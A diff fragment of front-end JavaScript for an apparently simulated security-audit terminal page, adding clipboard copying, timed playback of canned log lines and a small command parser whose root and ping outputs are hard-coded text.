-                        out.innerText += `\n[!] Unknown module: '${target}'. Type 'tools' for active list.`;
-                        out.scrollTop = out.scrollHeight;
+        function copyCommand() {
+            playSfx('click');
+            const cmd = document.getElementById('commandPreview')?.textContent;
+            if (cmd) {
+                navigator.clipboard.writeText(cmd).then(() => {
+                    const tag = document.getElementById('syntaxTag');
+                    if (tag) {
+                        tag.textContent = 'COPIED TO CLIPBOARD!';
+                        tag.style.color = 'var(--accent)';
+                        setTimeout(() => {
+                            tag.textContent = 'READY';
+                            tag.style.color = 'var(--text-muted)';
+                        }, 2000);
                     }
-                } else if (val === 'ping') {
-                    out.innerText += `\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.012 ms`;
-                    out.scrollTop = out.scrollHeight;
-                } else if (val === 'whoami') {
-                    out.innerText += `\nroot (operator uid=0 gid=0 groups=0(root),27(sudo))`;
-                    out.scrollTop = out.scrollHeight;
+                    appendLog(`Syntax copied to system clipboard: ${cmd}`, 'success');
+                });
+            }
+        }
+
+        function runExecution() {
+            if (isRunning) return;
+            isRunning = true;
+            playSfx('exec');
+
+            const item = DB[activeModule];
+            const btn = document.getElementById('runBtn');
+            const status = document.getElementById('terminalStatus');
+
+            if (btn) {
+                btn.disabled = true;
+                btn.innerHTML = '<span>⏳ EXECUTING AUDIT...</span>';
+            }
+            if (status) {
+                status.textContent = 'PROCESSING...';
+                status.style.color = 'var(--warning)';
+            }
+
+            appendLog(`EXECUTE: ${item.command}`, 'warning');
+
+            let index = 0;
+            const interval = setInterval(() => {
+                if (index < item.logs.length) {
+                    const log = item.logs[index];
+                    appendLog(log.text, log.type);
+                    playSfx('stream');
+                    index++;
                 } else {
-                    out.innerText += `\n[!] Command not recognized: '${val}'. Type 'help' for instructions.`;
-                    out.scrollTop = out.scrollHeight;
+                    clearInterval(interval);
+                    isRunning = false;
+                    if (btn) {
+                        btn.disabled = false;
+                        btn.innerHTML = '<span>⚡ EXECUTE AUDIT</span>';
+                    }
+                    if (status) {
+                        status.textContent = 'IDLE / READY';
+                        status.style.color = 'var(--accent)';
+                    }
+                    appendLog(`Task finished with return code 0 (SUCCESS).`, 'success');
+                }
+            }, 450);
+        }
+
+        function handleCliInput(e) {
+            if (e.key === 'Enter') {
+                const input = document.getElementById('cliInput');
+                if (!input) return;
+                const raw = input.value.trim();
+                if (!raw) return;
+
+                appendLog(`dx08@root:~# ${raw}`, 'info');
+                playSfx('click');
+                input.value = '';
+
+                const parts = raw.split(' ');
+                const cmd = parts[0].toLowerCase();
+
+                switch(cmd) {
+                    case 'help':
+                        appendLog('COMMAND SET: help | tools | mount <tool_key> | run | clear | cls | ping | whoami', 'dim');
+                        break;
+                    case 'tools':
+                        appendLog('AVAILABLE KEYS: ' + Object.keys(DB).join(', '), 'dim');
+                        break;
+                    case 'mount':
+                        if (parts[1] && DB[parts[1]]) {
+                            loadModule(parts[1]);
+                        } else {
+                            appendLog('Usage: mount <module_key>. Type "tools" to view keys.', 'danger');
+                        }
+                        break;
+                    case 'run':
+                        runExecution();
+                        break;
+                    case 'clear':
+                    case 'cls':
+                        clearTerminal();
+                        break;
+                    case 'whoami':
+                        appendLog('root (UID 0, GID 0, Capabilities: CAP_NET_RAW, CAP_SYS_ADMIN)', 'success');
+                        break;
+                    case 'ping':
+                        appendLog('PONG: Ingress grid connection nominal (24ms latency).', 'success');
+                        break;
+                    default:
+                        appendLog(`Unrecognized command: "${cmd}". Type "help" for syntax tree.`, 'warning');
+                        break;
                 }
             }
         }
 
-        // Init
+        // Live latency simulation
+        setInterval(() => {
+            const el = document.getElementById('telemetryLatency');
+            if (el) {
+                const ms = 18 + Math.floor(Math.random() * 14);
+                el.textContent = `${ms}ms`;
+            }
+        }, 3200);
+
+        // Initialization on Load
         window.addEventListener('DOMContentLoaded', () => {
-            renderModules();
-            selectModule('sqlmap');
+            checkScreenSize();
+            renderModulesList();
+            loadModule('ai_core');
         });
     </script>
 </body>
